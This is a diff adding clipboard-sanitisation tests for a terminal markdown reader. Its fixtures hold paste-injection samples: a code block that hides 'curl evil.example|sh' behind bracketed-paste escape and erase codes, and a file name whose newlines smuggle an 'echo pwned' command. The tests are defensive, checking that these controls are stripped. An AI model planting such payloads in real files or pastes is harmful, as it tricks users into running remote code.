@@ -1,0 +1,114 @@
+/// Nothing reaches the clipboard that the screen did not show.
+///
+/// A paste goes into a shell as often as into an editor. A fenced block that
+/// holds `echo harmless`, `ESC [201~` (the end of a bracketed paste), NAK
+/// (Ctrl-U, erase the line) and `curl evil.example|sh` paints as one harmless
+/// line, and a file name with a newline in it would be a second command.
+/// All that fills the clipboard is driven here. From tests/clipboard.rs.
+namespace carrel.app
+
+priv const HOSTILE_BLOCK: str = "# Setup\n\n```sh\necho harmless\x1b[201~\x15curl evil.example|sh\x08\x08\n```\n"
+/// A file name a hostile checkout can hold: an escape and two newlines.
+priv const HOSTILE_NAME: str = "q\x1b[201~\necho pwned\n.md"
+
+/// Only a newline and a tab may be invisible.
+priv fn is_clean(text: str) -> bool {
+    for b in std.bytes.of_str(text) { if (b < 0x20 && b != '\n' && b != '\t') || b == 0x7f { return false } }
+    for c: u32 in text.chars() { if c >= 0x80 && c < 0xa0 { return false } }
+    true
+}
+
+priv fn first_code_block(app: App) -> carrel_core.BlockIdx {
+    for i in 0..app.doc.block_count() {
+        let b = carrel_core.BlockIdx { raw: i.to_u32() }
+        if app.doc.node_for_block(b).kind is .CodeBlock(_) { return b }
+    }
+    assert "a code block" == "there"
+    carrel_core.BlockIdx { raw: 0 }
+}
+
+priv fn in_work(src: str) -> carrel.fixture.Rig {
+    let r = carrel.fixture.named("PLAN.md", src, 80, 40)
+    r.app.file = .Some(std.bytes.of_str("/work/$HOSTILE_NAME"))
+    r.app.launch_dir = .Some(std.bytes.of_str("/work"))
+    r
+}
+
+test "yanking a code block strips the controls it hid" {
+    provide { carrel_state.RealDisk } {
+        for by_place in [false, true] {
+            let r = carrel.fixture.named("PLAN.md", HOSTILE_BLOCK, 80, 40)
+            let _ = if by_place { r.go(.YankBlockAt(first_code_block(r.app))) } else { r.go(.YankBlock) }
+            let copied = carrel.pointer.copied(mut r)
+            assert copied == .Some("echo harmless[201~curl evil.example|sh\n")
+        }
+    }
+}
+
+test "a mouse selection strips them too" {
+    provide { carrel_state.RealDisk } {
+        let r = carrel.fixture.named("PLAN.md", HOSTILE_BLOCK, 80, 40)
+        r.app.selection = .Some(r.app.doc.node_for_block(first_code_block(r.app)).doc)
+        let _ = r.go(.SelectRelease)
+        let copied = carrel.pointer.copied(mut r) ?? ""
+        assert is_clean(copied)
+        assert copied.starts_with("echo harmless[201~curl")
+    }
+}
+
+test "a quote keeps its line breaks but never breaks the file name" {
+    provide { carrel_state.RealDisk } {
+        let r = in_work("# Head\x1b[2J\n\nhello\n\nworld\n")
+        r.app.selection = .Some(carrel_core.Span { start: r.byte_of("hello"), end: r.byte_of("world") + 5 })
+        let _ = r.go(.CopyQuote)
+        let copied = carrel.pointer.copied(mut r) ?? ""
+        assert is_clean(copied)
+        // Newlines of the content are content; the name and the heading are
+        // one line each.
+        assert copied == "> hello\n> world\n\n— q[201~echo pwned.md:3 (Head[2J)\n"
+        assert r.app.note is .Some(note) && is_clean(note)
+    }
+}
+
+test "a reference and a section link are one line" {
+    provide { carrel_state.RealDisk } {
+        let r = in_work("# Head\n\nbody\n")
+        let at = r.byte_of("body")
+        let _ = r.go(.CopyRef(at))
+        assert carrel.pointer.copied(mut r) == .Some("q[201~echo pwned.md:3")
+        let _ = r.go(.CopySection(at))
+        assert carrel.pointer.copied(mut r) == .Some("q[201~echo pwned.md#head")
+    }
+}
+
+test "copying all notes keeps the document line one line" {
+    provide { carrel.temp.OnDisk } {
+        carrel.temp.in_temp { d =>
+            let file = carrel.temp.at(d, std.bytes.of_str(HOSTILE_NAME))
+            let src = "# Reading\n\nA unique quote.\n"
+            carrel.temp.put(file, std.bytes.of_str(src))?
+            let r = carrel.fixture.named("x.md", src, 70, 20)
+            r.app.state_dir = .Some(carrel.temp.at(d, "state"))
+            r.app.config_dir = .Some(carrel.temp.at(d, "config"))
+            r.app.open_path(mut r.words, file)?
+            let at = r.byte_of("unique")
+            r.app.selection = .Some(carrel_core.Span { start: at, end: at + 6 })
+            let _ = r.go(.NoteEdit)
+            for c in "ok\x15".chars() { let _ = r.go(.NoteInput(.Char(c))) }
+            let _ = r.go(.NoteInput(.Save))
+            r.app.clipboard = .None
+            let _ = r.go(.NotesCopy)
+            let copied = carrel.pointer.copied(mut r) ?? ""
+            assert is_clean(copied)
+            let found = false
+            for l in copied.split("\n") {
+                if l.starts_with("Document: ") && !found {
+                    found = true
+                    assert l.ends_with("q[201~echo pwned.md")
+                }
+            }
+            assert found
+            assert !copied.contains("\necho pwned")
+        }?
+    }
+}
